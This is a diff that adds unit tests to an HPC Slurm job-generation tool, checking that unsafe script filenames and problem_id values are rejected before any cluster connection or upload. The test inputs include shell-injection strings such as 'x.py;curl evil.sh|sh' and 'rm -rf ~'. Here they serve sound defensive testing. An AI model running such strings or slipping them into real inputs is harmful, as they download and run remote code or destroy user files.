@@ -131,6 +131,61 @@ def test_generate_training_slurm_build_failure_does_not_upload(
 
 
 @pytest.mark.unit
+@pytest.mark.parametrize(
+    "bad_name",
+    ["evil; rm -rf ~.py", "my model.py", "x.py;curl evil.sh|sh", "$(whoami).py"],
+)
+def test_generate_training_slurm_rejects_unsafe_filename(
+    tmp_path, monkeypatch, mock_conn, bad_name
+):
+    """A filename with spaces/shell metacharacters is rejected before any upload.
+
+    The filename is interpolated into the bash command sbatch runs, so an unsafe
+    one could break or hijack it. Reject it -- and never connect/upload.
+    """
+    monkeypatch.chdir(tmp_path)
+    candidate = _write_candidate(tmp_path, name=bad_name)
+
+    with patch(
+        "src.tools.training_code_hpc.create_hpc_connection", return_value=mock_conn
+    ) as factory:
+        result = generate_training_slurm.invoke(
+            {"script_path": str(candidate), "host_alias": "euler"}
+        )
+
+    assert result["success"] is False
+    assert "Unsafe training script filename" in result["error"]
+    # Rejected before touching the cluster.
+    factory.assert_not_called()
+    mock_conn.put_file.assert_not_called()
+
+
+@pytest.mark.unit
+def test_generate_training_slurm_rejects_unsafe_problem_id(
+    tmp_path, monkeypatch, mock_conn
+):
+    """A problem_id with shell metacharacters is rejected before any upload."""
+    monkeypatch.chdir(tmp_path)
+    candidate = _write_candidate(tmp_path)
+
+    with patch(
+        "src.tools.training_code_hpc.create_hpc_connection", return_value=mock_conn
+    ) as factory:
+        result = generate_training_slurm.invoke(
+            {
+                "script_path": str(candidate),
+                "problem_id": 'beams2d"; rm -rf ~; "',
+                "host_alias": "euler",
+            }
+        )
+
+    assert result["success"] is False
+    assert "Unsafe problem_id" in result["error"]
+    factory.assert_not_called()
+    mock_conn.put_file.assert_not_called()
+
+
+@pytest.mark.unit
 def test_generate_training_slurm_missing_file(tmp_path):
     result = generate_training_slurm.invoke(
         {"script_path": str(tmp_path / "nope.py"), "host_alias": "euler"}
